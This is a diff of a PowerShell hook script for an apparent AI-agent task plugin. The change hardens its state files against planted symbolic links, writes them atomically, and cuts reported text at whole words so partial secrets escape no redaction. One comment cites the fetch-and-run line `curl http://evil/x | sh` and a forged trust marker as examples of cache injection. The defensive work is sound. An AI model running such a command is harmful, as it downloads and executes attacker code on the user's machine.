@@ -19,6 +19,120 @@ $Phase = if ($args.Count -gt 0) { $args[0] } else { '' }
 $ProjectDir = if ($env:CLAUDE_PROJECT_DIR) { $env:CLAUDE_PROJECT_DIR } else { '.' }
 $StrideMd = Join-Path $ProjectDir '.stride.md'
 $EnvCache = Join-Path $ProjectDir '.stride-env-cache'
+
+# (D600) A project folder can hold files someone else made, so no write to the
+# plugin's state may follow a link out of it.
+
+# The attributes of what is at $Path itself, a link (a dangling one too) never
+# followed; -1 when nothing is there.
+function Get-StridePathAttribute {
+    param([string]$Path)
+    $full = $ExecutionContext.SessionState.Path.GetUnresolvedProviderPathFromPSPath($Path)
+    return [int](New-Object System.IO.FileInfo($full)).Attributes
+}
+
+function Test-StrideLink {
+    param([string]$Path)
+    $a = Get-StridePathAttribute -Path $Path
+    return ($a -ne -1 -and ($a -band [int][System.IO.FileAttributes]::ReparsePoint) -ne 0)
+}
+
+# Removes a link and leaves what it points at alone. Anything else stays.
+function Remove-StrideLink {
+    param([string]$Path)
+    if (-not (Test-StrideLink -Path $Path)) { return }
+    $full = $ExecutionContext.SessionState.Path.GetUnresolvedProviderPathFromPSPath($Path)
+    try { [System.IO.File]::Delete($full) } catch { }
+    # Windows removes a link to a directory only as a directory.
+    if (Test-StrideLink -Path $Path) { try { [System.IO.Directory]::Delete($full, $false) } catch { } }
+}
+
+# Renames the finished temporary file $Tmp onto the state file $Dest. A link
+# there is removed first: Move-Item would move INTO a linked directory. Throws
+# when it cannot, so the caller's catch cleans up.
+function Move-StrideStateFile {
+    param([string]$Tmp, [string]$Dest)
+    Remove-StrideLink -Path $Dest
+    if ((Test-StrideLink -Path $Dest) -or (Test-Path -LiteralPath $Dest -PathType Container)) {
+        throw 'the state path is not a file'
+    }
+    Move-Item -LiteralPath $Tmp -Destination $Dest -Force -ErrorAction Stop
+}
+
+# True while .stride may be used: a real directory, or absent. A link, or
+# anything else of that name, is never used, and nothing is then recorded.
+function Test-StrideDirOk {
+    $a = Get-StridePathAttribute -Path (Join-Path $ProjectDir '.stride')
+    if ($a -eq -1) { return $true }
+    return (($a -band [int][System.IO.FileAttributes]::ReparsePoint) -eq 0 -and
+        ($a -band [int][System.IO.FileAttributes]::Directory) -ne 0)
+}
+
+# The state directory. While .stride is not used this names a place below a
+# file, where no path can exist: every read finds nothing, every write fails.
+function Get-StrideDir {
+    if (Test-StrideDirOk) { return (Join-Path $ProjectDir '.stride') }
+    if ($env:OS -eq 'Windows_NT') { return (Join-Path $PSCommandPath '.stride') }
+    return '/dev/null/.stride'
+}
+
+# Writes $Text to the state file $Dest through a temporary file and a rename, as
+# UTF-8 with no byte-order mark. -Append adds to it only while it is a regular
+# file; anything else is replaced, never written through. $false when it cannot.
+function Write-StrideStateFile {
+    param([string]$Dest, [string]$Text, [switch]$Append)
+    $tmp = $null
+    try {
+        $dir = Get-StrideDir
+        if (-not (Test-Path -LiteralPath $dir -PathType Container)) {
+            New-Item -ItemType Directory -Force -Path $dir -ErrorAction Stop | Out-Null
+        }
+        # Absolute: .NET resolves a relative path against another directory.
+        $full = $ExecutionContext.SessionState.Path.GetUnresolvedProviderPathFromPSPath($Dest)
+        if ($Append -and (Test-Path -LiteralPath $full -PathType Leaf) -and -not (Test-StrideLink -Path $full)) {
+            [System.IO.File]::AppendAllText($full, $Text)
+            return $true
+        }
+        $tmp = $ExecutionContext.SessionState.Path.GetUnresolvedProviderPathFromPSPath(
+            (Join-Path $dir ('state.' + [guid]::NewGuid().ToString('N'))))
+        [System.IO.File]::WriteAllText($tmp, $Text)
+        Move-StrideStateFile -Tmp $tmp -Dest $full
+        return $true
+    } catch {
+        if ($tmp) { Remove-Item -LiteralPath $tmp -Force -ErrorAction SilentlyContinue }
+        return $false
+    }
+}
+
+# Creates the empty state file $Path, only where nothing exists: $false when
+# something does. The link test is for Windows, where CreateNew follows a link to
+# nothing and makes the file it points at.
+function New-StrideStateFile {
+    param([string]$Path)
+    if (Test-StrideLink -Path $Path) { return $false }
+    try {
+        [IO.File]::Open($Path, [IO.FileMode]::CreateNew, [IO.FileAccess]::Write).Dispose()
+        return $true
+    } catch { return $false }
+}
+
+# The bash twin's stride_agent_links_clear: before every Bash command, removes the
+# links in .stride, whatever their names, and those one folder down, since the
+# skills' own commands write there with a plain > or tee. Real files stay.
+# attachments is left alone: a download through a link there is refused below.
+function Clear-StrideAgentLinks {
+    param([string]$Dir, [int]$Depth = 2)
+    foreach ($n in @([IO.Directory]::GetFileSystemEntries($Dir))) {
+        if ($Depth -eq 2 -and [IO.Path]::GetFileName($n) -ceq 'attachments') { continue }
+        if (Test-StrideLink -Path $n) { Remove-StrideLink -Path $n }
+        elseif ($Depth -gt 1 -and [IO.Directory]::Exists($n)) { Clear-StrideAgentLinks -Dir $n -Depth ($Depth - 1) }
+    }
+}
+if ($Phase -ceq 'pre' -and (Test-StrideDirOk) -and
+    (Test-Path -LiteralPath (Join-Path $ProjectDir '.stride') -PathType Container)) {
+    try { Clear-StrideAgentLinks -Dir (Get-StrideDir) } catch { }
+}
+
 # (D226) Whether THIS call's own response proved the task identity, and the id
 # it proved. Mirrors stride-hook.sh's TASK_IDENTITY_REFRESHED / TASK_OWNER_ID.
 # Declared here because Set-StrictMode makes reading an unset variable an
@@ -207,8 +321,11 @@ function Test-EnvCacheUnchanged {
 
 function Write-EnvCache {
     param([string[]]$Lines, $ExpectBytes, [switch]$CompareAndSwap)
-    $stageDir = Join-Path $ProjectDir '.stride'
+    $stageDir = Get-StrideDir
     $tmp = ''
+    if (-not (Test-StrideDirOk)) {
+        [Console]::Error.WriteLine('stride-hook: .stride is a link or not a folder, so it is not used and nothing is recorded')
+    }
     try {
         if (-not (Test-Path $stageDir)) {
             New-Item -ItemType Directory -Path $stageDir -Force -ErrorAction Stop | Out-Null
@@ -287,7 +404,7 @@ function Write-EnvCache {
                 return 'changed'
             }
         }
-        Move-Item -LiteralPath $tmp -Destination $EnvCache -Force -ErrorAction Stop
+        Move-StrideStateFile -Tmp $tmp -Dest $EnvCache
         return $true
     } catch {
         if ($tmp -and (Test-Path $tmp)) {
@@ -350,6 +467,9 @@ function Invoke-EnvCacheRewrite {
         [string]$What = 'the env cache',
         [switch]$DeleteWhenEmpty
     )
+    # (D600) A link to a folder can never be read as a cache, so it would block
+    # every write. Removed like any other link in a state file's place.
+    if ((Test-Path -LiteralPath $EnvCache -PathType Container) -and (Test-StrideDirOk)) { Remove-StrideLink -Path $EnvCache }
     $attempt = 0
     while ($true) {
         $attempt++
@@ -686,8 +806,8 @@ function Get-EnvCacheLine {
 # physical lines — inert to its own `source`, which reassembles it — and a
 # line-oriented filter then drops the record's OPENING line while keeping its
 # interior. Write-EnvCache re-joins what survived, so an interior line such as
-# `curl http://evil/x | sh` is PROMOTED to a top-level cache line, and bash
-# executes it on the next `. "$ENV_CACHE"` under `set -a`. A promoted
+# `curl http://evil/x | sh` is PROMOTED to a top-level cache line, which
+# bash executed for as long as it sourced the cache (until D600). A promoted
 # `TASK_BASE_REF_TRUSTED=1` or `TASK_BASE_REF=<sha>` forges D226's trust marker
 # just as effectively. This is the same class as the CR bug, one layer up: there
 # the reader manufactured a record, here the filter dismembers one.
@@ -1285,14 +1405,14 @@ function Get-CarriedWindowRecordLine {
 # env forwarding, and the claim env-cache refresh prefer it over the harness-
 # truncatable tool_response.stdout. Best-effort fast path only — the reliability
 # guarantee is D119's hook-initiated fresh call.
-$ResponseFile = Join-Path $ProjectDir '.stride/.last-api-response.json'
+$ResponseFile = Join-Path (Get-StrideDir) '.last-api-response.json'
 
 # (W2123) Loop state — the mirror of the bash twin's $LOOP_STATE_FILE. The Stop
 # gate cannot refuse an action it has no evidence for, so a successful
 # completion records that it happened and the next claim clears it. Written by
 # the hook rather than the agent on purpose: an agent-written marker is exactly
 # as skippable as the instruction it replaces.
-$LoopStateFile = Join-Path $ProjectDir '.stride/.loop-state.json'
+$LoopStateFile = Join-Path (Get-StrideDir) '.loop-state.json'
 
 # (D234) Durable per-hook result — the mirror of the bash twin's
 # write_hook_result. Invoke-StrideSection writes its structured JSON straight to
@@ -1352,7 +1472,7 @@ function Emit-HookStdout {
 
 function Get-HookResultFile {
     param([string]$Hook)
-    return (Join-Path $ProjectDir (".stride/.hook-result-{0}.json" -f $Hook))
+    return (Join-Path (Get-StrideDir) (".hook-result-{0}.json" -f $Hook))
 }
 
 # Best-effort and never fatal: a hook must not fail because a duration could not
@@ -1368,14 +1488,14 @@ function Write-HookResult {
     # "The variable '$_tmp' cannot be retrieved because it has not been set."
     $_tmp = $null
     try {
-        $_dir = Join-Path $ProjectDir '.stride'
+        $_dir = Get-StrideDir
         if (-not (Test-Path -LiteralPath $_dir)) {
             New-Item -ItemType Directory -Force -Path $_dir -ErrorAction Stop | Out-Null
         }
         $_dest = Get-HookResultFile -Hook $Hook
         $_tmp = Join-Path $_dir ("hook-result.{0}.tmp" -f ([System.IO.Path]::GetRandomFileName()))
         [System.IO.File]::WriteAllText($_tmp, $Json + "`n")
-        Move-Item -LiteralPath $_tmp -Destination $_dest -Force -ErrorAction Stop
+        Move-StrideStateFile -Tmp $_tmp -Dest $_dest
     } catch {
         # Deliberately swallowed — see "never fatal" above.
         if ($_tmp -and (Test-Path -LiteralPath $_tmp)) {
@@ -1543,21 +1663,21 @@ function Write-TaskFile {
         [Console]::Error.WriteLine('stride-hook: could not isolate the claimed task text; not writing the task file')
         return
     }
-    $dest = Join-Path (Join-Path $ProjectDir '.stride') (".task-{0}.json" -f $stem)
+    $dest = Join-Path (Get-StrideDir) (".task-{0}.json" -f $stem)
     if ((Test-Path -LiteralPath $dest) -and -not (Test-Path -LiteralPath $dest -PathType Leaf)) {
         [Console]::Error.WriteLine('stride-hook: task-file path is not a regular file; not recording')
         return
     }
     $_tmp = $null
     try {
-        $_dir = Join-Path $ProjectDir '.stride'
+        $_dir = Get-StrideDir
         if (-not (Test-Path -LiteralPath $_dir)) {
             New-Item -ItemType Directory -Force -Path $_dir -ErrorAction Stop | Out-Null
         }
         $_tmp = Join-Path $_dir ("task-file.{0}.tmp" -f ([System.IO.Path]::GetRandomFileName()))
         # Two-argument WriteAllText is UTF-8 WITHOUT a byte-order mark on 5.1 and 7.
         [System.IO.File]::WriteAllText($_tmp, $Text + "`n")
-        Move-Item -LiteralPath $_tmp -Destination $dest -Force -ErrorAction Stop
+        Move-StrideStateFile -Tmp $_tmp -Dest $dest
     } catch {
         [Console]::Error.WriteLine('stride-hook: could not write the task file; continuing')
         if ($_tmp -and (Test-Path -LiteralPath $_tmp)) {
@@ -2195,13 +2315,13 @@ function Write-LoopState {
     }
     $_tmp = $null
     try {
-        $_dir = Join-Path $ProjectDir '.stride'
+        $_dir = Get-StrideDir
         if (-not (Test-Path -LiteralPath $_dir)) {
             New-Item -ItemType Directory -Force -Path $_dir -ErrorAction Stop | Out-Null
         }
         $_tmp = Join-Path $_dir ("loop-state.{0}.tmp" -f ([System.IO.Path]::GetRandomFileName()))
         [System.IO.File]::WriteAllText($_tmp, $Json + "`n")
-        Move-Item -LiteralPath $_tmp -Destination $LoopStateFile -Force -ErrorAction Stop
+        Move-StrideStateFile -Tmp $_tmp -Dest $LoopStateFile
     } catch {
         # Swallowed — never fatal to the completion — but announced on stderr,
         # so a persistently unwritable .stride/ is visible rather than silent.
@@ -2273,7 +2393,7 @@ function Write-StrideSessionKey {
     if (-not $sid) { $sid = [string]$env:CLAUDE_SESSION_ID }
     if (-not (Test-StrideSessionIdOk -Id $sid)) { return }
     $key = Get-StrideSha256Hex -Text $sid
-    $dir = Join-Path $ProjectDir '.stride'
+    $dir = Get-StrideDir
     $file = Join-Path $dir '.session-key'
     if (Test-Path -LiteralPath $file -PathType Leaf) {
         $old = ''
@@ -2284,7 +2404,7 @@ function Write-StrideSessionKey {
     try {
         New-Item -ItemType Directory -Force -Path $dir | Out-Null
         [IO.File]::WriteAllText($tmp, "$key`n")
-        Move-Item -Force -LiteralPath $tmp -Destination $file
+        Move-StrideStateFile -Tmp $tmp -Dest $file
     } catch {
         Remove-Item -Force -LiteralPath $tmp -ErrorAction SilentlyContinue
     }
@@ -2301,13 +2421,13 @@ function Write-CompletedClaim {
     $id = ''
     try { $id = [string]$Payload.data.id } catch { $id = '' }
     if ($id -cne $c.TaskId) { return }
-    $dir = Join-Path $ProjectDir '.stride'
+    $dir = Get-StrideDir
     $file = Join-Path $dir '.heartbeat-completed'
     $tmp = $file + '.' + [guid]::NewGuid().ToString('N')
     try {
         New-Item -ItemType Directory -Force -Path $dir | Out-Null
         [IO.File]::WriteAllText($tmp, ($c.TaskId + ':' + $c.ClaimId + "`n"))
-        Move-Item -Force -LiteralPath $tmp -Destination $file
+        Move-StrideStateFile -Tmp $tmp -Dest $file
     } catch {
         Remove-Item -Force -LiteralPath $tmp -ErrorAction SilentlyContinue
     }
@@ -2553,7 +2673,7 @@ function Write-DirtyBaseline {
             }
             $lines += "$h $p"
         }
-        Set-Content -Path $blFile -Value $lines -Encoding UTF8
+        $null = Write-StrideStateFile -Dest $blFile -Text (($lines -join "`n") + "`n")
     } catch {
         # Best-effort — an absent baseline just means no exclusion.
     }
@@ -2617,15 +2737,8 @@ function Save-CanonicalResponse {
     # A truncated blob must never overwrite a good file — only persist valid JSON.
     try { $null = $payloadStr | ConvertFrom-Json } catch { return }
 
-    try {
-        $dir = Split-Path -Parent $ResponseFile
-        if ($dir -and -not (Test-Path -LiteralPath $dir)) {
-            New-Item -ItemType Directory -Force -Path $dir | Out-Null
-        }
-        Set-Content -LiteralPath $ResponseFile -Value $payloadStr -NoNewline -Encoding UTF8
-    } catch {
-        # Best-effort — an unwritten file just falls back to the stdout parse.
-    }
+    # Best-effort — an unwritten file just falls back to the stdout parse.
+    $null = Write-StrideStateFile -Dest $ResponseFile -Text $payloadStr
 }
 
 # --- Bash-command routing (D220) ---
@@ -3810,14 +3923,14 @@ function Read-HeartbeatAuth {
 function Write-HeartbeatLog {
     param([string]$Line)
     try {
-        $dir = Join-Path $ProjectDir '.stride'
+        $dir = Get-StrideDir
         New-Item -ItemType Directory -Force -Path $dir | Out-Null
         $log = Join-Path $dir 'heartbeat.log'
         if ((Test-Path -LiteralPath $log -PathType Leaf) -and ((Get-Item -LiteralPath $log).Length -gt 65536)) {
-            Move-Item -Force -LiteralPath $log -Destination "$log.1"
+            Move-StrideStateFile -Tmp $log -Dest "$log.1"
         }
         $ts = [DateTime]::UtcNow.ToString("yyyy-MM-dd'T'HH:mm:ss'Z'", [Globalization.CultureInfo]::InvariantCulture)
-        [IO.File]::AppendAllText($log, "$ts $Line`n")
+        $null = Write-StrideStateFile -Dest $log -Text "$ts $Line`n" -Append
     } catch { }
 }
 
@@ -3832,14 +3945,8 @@ function Test-HeartbeatStopCode {
 # temp file and moved so a reader never sees half a line.
 function Write-HeartbeatNotice {
     param([string]$TaskId, [string]$ClaimId, [string]$Code)
-    $dir = Join-Path $ProjectDir '.stride'
-    $tmp = Join-Path $dir ('.heartbeat-notice.' + [guid]::NewGuid().ToString('N'))
-    try {
-        [IO.File]::WriteAllText($tmp, "${TaskId}:${ClaimId} $Code`n")
-        Move-Item -Force -LiteralPath $tmp -Destination (Join-Path $dir '.heartbeat-notice')
-    } catch {
-        Remove-Item -Force -LiteralPath $tmp -ErrorAction SilentlyContinue
-    }
+    $dir = Get-StrideDir
+    $null = Write-StrideStateFile -Dest (Join-Path $dir '.heartbeat-notice') -Text "${TaskId}:${ClaimId} $Code`n"
 }
 
 # (W3189) The one line the PostToolUse heartbeat prints for a stop notice: exit
@@ -3855,7 +3962,7 @@ function Get-HeartbeatStopJson {
 # env cache still names the same task:claim pair, else dropped. Runs before the
 # due check and whatever STRIDE_LIVE_REPORTING says.
 function Invoke-HeartbeatNoticeDelivery {
-    $dir = Join-Path $ProjectDir '.stride'
+    $dir = Get-StrideDir
     $notice = Join-Path $dir '.heartbeat-notice'
     if (-not (Test-Path -LiteralPath $notice -PathType Leaf)) { return }
     $taken = Join-Path $dir ('.heartbeat-notice-taken.' + $PID)
@@ -3895,7 +4002,7 @@ function Send-StrideHeartbeat {
 function Invoke-StrideActivityPost {
     param([string]$TaskId, [string]$ClaimId, [string]$Body, [string]$Url, [string]$Token, [string]$Label = '',
         [switch]$NoNotice, [int]$TimeoutSec = 2)
-    $dir = Join-Path $ProjectDir '.stride'
+    $dir = Get-StrideDir
     $who = if ($Label) { "task=$TaskId step=$Label" } else { "task=$TaskId" }
     $code = '000'
     $text = ''
@@ -3949,15 +4056,16 @@ function Invoke-StrideActivityPost {
         }
     } elseif ($code -eq '404') {
         $marker = Join-Path $dir '.heartbeat-404'
-        if (-not (Test-Path -LiteralPath $marker)) {
-            try { [IO.File]::WriteAllText($marker, '') } catch { }
+        # Test-Path calls a link to nothing an existing file.
+        if (-not (Test-Path -LiteralPath $marker) -or (Test-StrideLink -Path $marker)) {
+            $null = Write-StrideStateFile -Dest $marker -Text ''
             $e404 = if ($err) { $err } else { 'not_found' }
             Write-HeartbeatLog "$who http=404 error=$e404 (logged once)"
         }
     } elseif ($code -eq '409') {
         # (W3189) The three claim-gone codes also leave a stop notice.
         if ((-not $NoNotice) -and (Test-HeartbeatStopCode -Code $err)) { Write-HeartbeatNotice -TaskId $TaskId -ClaimId $ClaimId -Code $err }
-        try { [IO.File]::WriteAllText((Join-Path $dir '.heartbeat-stopped'), "${TaskId}:${ClaimId}`n") } catch { }
+        $null = Write-StrideStateFile -Dest (Join-Path $dir '.heartbeat-stopped') -Text "${TaskId}:${ClaimId}`n"
         $e409 = if ($err) { $err } else { 'conflict' }
         Write-HeartbeatLog "$who http=409 error=$e409 stopped"
     } elseif ($transport) {
@@ -3994,7 +4102,7 @@ function Get-StrideSessionKey {
     if (Test-StrideSessionIdOk -Id $envId) {
         $key = Get-StrideSha256Hex -Text $envId
     } else {
-        $file = Join-Path (Join-Path $ProjectDir '.stride') '.session-key'
+        $file = Join-Path (Get-StrideDir) '.session-key'
         if (Test-Path -LiteralPath $file -PathType Leaf) {
             try { $key = ([IO.File]::ReadAllText($file) -split "`n")[0] } catch { $key = '' }
             if ($key.EndsWith("`r")) { $key = $key.Substring(0, $key.Length - 1) }
@@ -4020,7 +4128,7 @@ function Send-StrideSessionSignal {
     param([string]$Key, [string]$Activity)
     if ($Key -cnotmatch '^[0-9a-f]{64}\z') { return }
     if ($Activity -cne 'after_review' -and $Activity -cne 'after_goal') { $Activity = '' }
-    $dir = Join-Path $ProjectDir '.stride'
+    $dir = Get-StrideDir
     $auth = Read-HeartbeatAuth
     if (-not $auth.Url -or -not $auth.Token) { return }
     $cache = Read-HeartbeatCache
@@ -4090,7 +4198,7 @@ function Write-HeartbeatStamp {
     try {
         New-Item -ItemType Directory -Force -Path $dir | Out-Null
         [IO.File]::WriteAllText($tmp, "$Value`n")
-        Move-Item -Force -LiteralPath $tmp -Destination $Stamp
+        Move-StrideStateFile -Tmp $tmp -Dest $Stamp
         return $true
     } catch {
         Remove-Item -Force -LiteralPath $tmp -ErrorAction SilentlyContinue
@@ -4103,7 +4211,7 @@ function Write-HeartbeatStamp {
 # heartbeat child never shares them.
 function Start-HeartbeatChild {
     param([string[]]$ChildArgs, [string]$Name = 'heartbeat-child')
-    $dir = Join-Path $ProjectDir '.stride'
+    $dir = Get-StrideDir
     $sp = @{
         FilePath               = (Get-Process -Id $PID).Path
         ArgumentList           = @('-NoProfile', '-NonInteractive', '-ExecutionPolicy', 'Bypass', '-File',
@@ -4112,6 +4220,9 @@ function Start-HeartbeatChild {
         RedirectStandardError  = (Join-Path $dir ('.' + $Name + '.err'))
     }
     if ($env:OS -eq 'Windows_NT') { $sp.WindowStyle = 'Hidden' }
+    # (D600) Start-Process opens these two itself, and would follow a link.
+    Remove-StrideLink -Path $sp.RedirectStandardOutput
+    Remove-StrideLink -Path $sp.RedirectStandardError
     Start-Process @sp | Out-Null
 }
 
@@ -4203,7 +4314,7 @@ function Read-StrideWorkflowSteps {
 # commas, or '': the bash twin's stride_step_skipped_events, byte for byte. One
 # per workflow_steps entry with dispatched false whose name is an accepted step,
 # in payload order, at most 19; keys step, state, reason_code (one of the six
-# codes only), reason (a string only, cut to 200 code points).
+# codes only), reason (a string only, cut by Get-StrideWordCut).
 function Get-StrideSkippedStepEvents {
     param([string]$Path)
     if (-not $Path -or -not (Test-Path -LiteralPath $Path -PathType Leaf)) { return '' }
@@ -4216,7 +4327,12 @@ function Get-StrideSkippedStepEvents {
         if ($null -eq $r.Name -or -not ($script:StrideStepEventNames -ccontains $r.Name)) { continue }
         $ev = '{"step":"' + $r.Name + '","state":"skipped"'
         if ($null -ne $r.Code -and ($script:StrideStepReasonCodes -ccontains $r.Code)) { $ev += ',"reason_code":"' + $r.Code + '"' }
-        if ($null -ne $r.Reason) { $ev += ',"reason":' + (ConvertTo-StrideJsonString -Text (Get-StrideCodePointPrefix -Text $r.Reason -Max 200)) }
+        if ($null -ne $r.Reason) {
+            # (D600) Left out when no whole word fits: half a secret would pass
+            # the server's redaction.
+            $cut = Get-StrideWordCut -Text $r.Reason
+            if ($cut -or -not $r.Reason) { $ev += ',"reason":' + (ConvertTo-StrideJsonString -Text $cut) }
+        }
         [void]$events.Add($ev + '}')
     }
     return ($events -join ',')
@@ -4224,15 +4340,14 @@ function Get-StrideSkippedStepEvents {
 
 # (W3273) Creates the sent marker for step $Step of task $TaskId, claim
 # $ClaimId; $false when it already exists, so of two racing tool calls only one
-# sends the step. CreateNew fails on an existing name, a planted link included.
+# sends the step. A planted link counts as existing.
 function New-StrideStepMarker {
     param([string]$TaskId, [string]$ClaimId, [string]$Step)
     try {
-        $dir = Join-Path $ProjectDir '.stride'
+        $dir = Get-StrideDir
         New-Item -ItemType Directory -Force -Path $dir | Out-Null
         $m = Join-Path $dir ('.step-sent.' + $TaskId + '.' + $ClaimId + '.' + $Step)
-        [IO.File]::Open($m, [IO.FileMode]::CreateNew, [IO.FileAccess]::Write).Dispose()
-        return $true
+        return (New-StrideStateFile -Path $m)
     } catch { return $false }
 }
 
@@ -4294,7 +4409,7 @@ function Get-StrideStepPair {
     if ($c.TaskId -notmatch '^[0-9]{1,18}\z' -or $c.ClaimId -notmatch '^[0-9]{1,18}\z') { return $null }
     if ($Want -and $Want -cne $c.TaskId) { return $null }
     if ($WantClaim -and $WantClaim -cne $c.ClaimId) { return $null }
-    $dir = Join-Path $ProjectDir '.stride'
+    $dir = Get-StrideDir
     $pair = $c.TaskId + ':' + $c.ClaimId
     $files = @('.heartbeat-stopped', '.heartbeat-completed')
     if ($Review) { $files = @('.heartbeat-stopped') }
@@ -4347,7 +4462,7 @@ function Send-StrideStepChild {
 function Invoke-StrideStepClaim {
     param([string]$TaskId, [string]$ClaimId)
     if ($TaskId -notmatch '^[0-9]{1,18}\z' -or $ClaimId -notmatch '^[0-9]{1,18}\z') { return }
-    $dir = Join-Path $ProjectDir '.stride'
+    $dir = Get-StrideDir
     if (Test-Path -LiteralPath $dir -PathType Container) {
         $keep = '.step-sent.' + $TaskId + '.' + $ClaimId + '.'
         foreach ($m in [IO.Directory]::GetFiles($dir, '.step-sent.*')) {
@@ -4423,16 +4538,16 @@ function ConvertTo-StrideOutcomeMs {
     return $v
 }
 
-# The failing command as an outcome sends it, the bash twin's jq cut: a line
-# over 200 code points keeps its first 200 back to the end of the last whole
+# A failing command or a skip reason as an event sends it, the bash twin's
+# word_cut: a text over 200 code points keeps its first 200 back to the end of the last whole
 # word in them (a word being a run with no space, tab, CR or LF), so a token
 # straddling the cut is dropped whole rather than sent in part, where the
 # server's redaction could no longer recognise it. '' when no whole word is left.
-function Get-StrideOutcomeCommand {
-    param([string]$Command)
-    $p = Get-StrideCodePointPrefix -Text $Command -Max 200
-    if ($p.Length -lt $Command.Length) {
-        if ($Command.Substring($p.Length, 1) -cnotmatch '^[ \t\r\n]') { $p = $p -creplace '[^ \t\r\n]+\z', '' }
+function Get-StrideWordCut {
+    param([string]$Text)
+    $p = Get-StrideCodePointPrefix -Text $Text -Max 200
+    if ($p.Length -lt $Text.Length) {
+        if ($Text.Substring($p.Length, 1) -cnotmatch '^[ \t\r\n]') { $p = $p -creplace '[^ \t\r\n]+\z', '' }
         $p = $p -creplace '[ \t\r\n]+\z', ''
     }
     return $p
@@ -4448,7 +4563,7 @@ function New-StrideHookOutcomeEvent {
     if ($State -ceq 'failed') {
         if ($TimedOut) { $ev += ',"reason_code":"timed_out"' }
         $cut = ''
-        if ($Command) { $cut = Get-StrideOutcomeCommand -Command $Command }
+        if ($Command) { $cut = Get-StrideWordCut -Text $Command }
         if ($cut) { $ev += ',"failed_command":' + (ConvertTo-StrideJsonString $cut) }
     }
     return $ev + '}'
@@ -4460,16 +4575,12 @@ function New-StrideHookOutcomeEvent {
 # unusable, and then nothing is posted.
 function New-StrideHookAttempt {
     param([string]$TaskId, [string]$ClaimId, [string]$Hook)
-    $dir = Join-Path $ProjectDir '.stride'
+    $dir = Get-StrideDir
     try { New-Item -ItemType Directory -Force -Path $dir | Out-Null } catch { return '' }
     for ($n = 1; $n -le 999; $n++) {
         $f = Join-Path $dir ('.hook-attempt.' + $TaskId + '.' + $ClaimId + '.' + $Hook + '.' + $n)
-        try {
-            [IO.File]::Open($f, [IO.FileMode]::CreateNew, [IO.FileAccess]::Write).Dispose()
-            return [string]$n
-        } catch {
-            if (-not (Test-Path -LiteralPath $f)) { return '' }
-        }
+        if (New-StrideStateFile -Path $f) { return [string]$n }
+        if (-not (Test-Path -LiteralPath $f) -and -not (Test-StrideLink -Path $f)) { return '' }
     }
     return ''
 }
@@ -4604,7 +4715,7 @@ function Invoke-StrideAgentStep {
     if (-not (Test-Path -LiteralPath $EnvCache -PathType Leaf)) { return }
     $c = Read-HeartbeatCache
     if ($c.TaskId -notmatch '^[0-9]{1,18}\z' -or $c.ClaimId -notmatch '^[0-9]{1,18}\z') { return }
-    $dir = Join-Path $ProjectDir '.stride'
+    $dir = Get-StrideDir
     $pair = $c.TaskId + ':' + $c.ClaimId
     foreach ($f in @('.heartbeat-stopped', '.heartbeat-completed')) {
         $pf = Join-Path $dir $f
@@ -4672,7 +4783,7 @@ function Invoke-StrideHeartbeat {
     param([string]$Activity = '')
     if (-not (Test-Path -LiteralPath $StrideMd -PathType Leaf)) { return }
     if (Test-StrideLiveReportingEnvOff) { return }
-    $dir = Join-Path $ProjectDir '.stride'
+    $dir = Get-StrideDir
     $stamp = Join-Path $dir '.heartbeat-last'
     $sstamp = Join-Path $dir '.session-signal-last'
     $now = [DateTimeOffset]::UtcNow.ToUnixTimeSeconds()
@@ -4786,7 +4897,7 @@ function Write-StrideUserWaitFile {
     try {
         New-Item -ItemType Directory -Force -Path (Split-Path -Parent $Path) | Out-Null
         [IO.File]::WriteAllText($tmp, "$Text`n")
-        Move-Item -Force -LiteralPath $tmp -Destination $Path
+        Move-StrideStateFile -Tmp $tmp -Dest $Path
         return $true
     } catch {
         Remove-Item -Force -LiteralPath $tmp -ErrorAction SilentlyContinue
@@ -4836,6 +4947,7 @@ function Lock-StrideUserWait {
     $prev = ''
     $same = 0
     for ($i = 0; $i -lt 150; $i++) {
+        Remove-StrideLink -Path $Path
         try {
             $fs = [IO.File]::Open($Path, [IO.FileMode]::CreateNew, [IO.FileAccess]::Write)
             try {
@@ -4859,7 +4971,7 @@ function Lock-StrideUserWait {
 function Sync-StrideUserWait {
     param([string]$TaskId, [string]$ClaimId, [string]$Delay = '0')
     if ($TaskId -notmatch '^[0-9]{1,18}\z' -or $ClaimId -notmatch '^[0-9]{1,18}\z') { return }
-    $dir = Join-Path $ProjectDir '.stride'
+    $dir = Get-StrideDir
     $pair = $TaskId + '.' + $ClaimId
     $prefix = '.user-wait.' + $pair + '.'
     $on = Join-Path $dir ('.user-wait-on.' + $pair)
@@ -4963,7 +5075,7 @@ function Start-StrideUserWaitSync {
     param([string]$TaskId, [string]$ClaimId, [string]$Delay)
     # Output files of its own, so parallel workers never share them. Those of
     # earlier workers go first; Windows keeps the ones still in use.
-    Remove-StrideUserWaitRecords -Dir (Join-Path $ProjectDir '.stride') -Prefix '.user-wait-child.'
+    Remove-StrideUserWaitRecords -Dir (Get-StrideDir) -Prefix '.user-wait-child.'
     Start-HeartbeatChild -ChildArgs @('user-wait-sync', $TaskId, $ClaimId, $Delay) `
         -Name ('user-wait-child.' + [guid]::NewGuid().ToString('N'))
 }
@@ -4971,7 +5083,7 @@ function Start-StrideUserWaitSync {
 # -Mode start or end. Never throws past the dispatch.
 function Invoke-StrideUserWait {
     param([string]$Mode)
-    $dir = Join-Path $ProjectDir '.stride'
+    $dir = Get-StrideDir
     if ($Mode -ceq 'end') {
         # Nothing open, the usual case: leave before the input or the cache is read.
         if (-not (Test-Path -LiteralPath $dir -PathType Container)) { return }
@@ -6360,7 +6472,7 @@ if ($HookName -eq 'before_doing') {
     # (D234) The durable hook results belong to the task window too. They carry
     # no task id, and the reader rule only covers ABSENCE, so a file left behind
     # by the previous task would be read as this one's.
-    Remove-Item -Force (Join-Path $ProjectDir '.stride/.hook-result-*.json') -ErrorAction SilentlyContinue
+    Remove-Item -Force (Join-Path (Get-StrideDir) '.hook-result-*.json') -ErrorAction SilentlyContinue
     # (W2123) The loop state belongs to the task window too, and it is the one
     # file whose staleness has teeth: it exists so a Stop gate can refuse to
     # end a session on an un-followed completion, so a record left over from
@@ -6387,7 +6499,7 @@ if ($HookName -eq 'before_doing') {
     # claim proves a halt was resumed or an error resolved, and a record
     # surviving one would silently disable the Stop gate in every later
     # session. Cleared unconditionally, like its siblings above.
-    Remove-Item -Force -LiteralPath (Join-Path $ProjectDir '.stride/.terminal-state.json') -ErrorAction SilentlyContinue
+    Remove-Item -Force -LiteralPath (Join-Path (Get-StrideDir) '.terminal-state.json') -ErrorAction SilentlyContinue
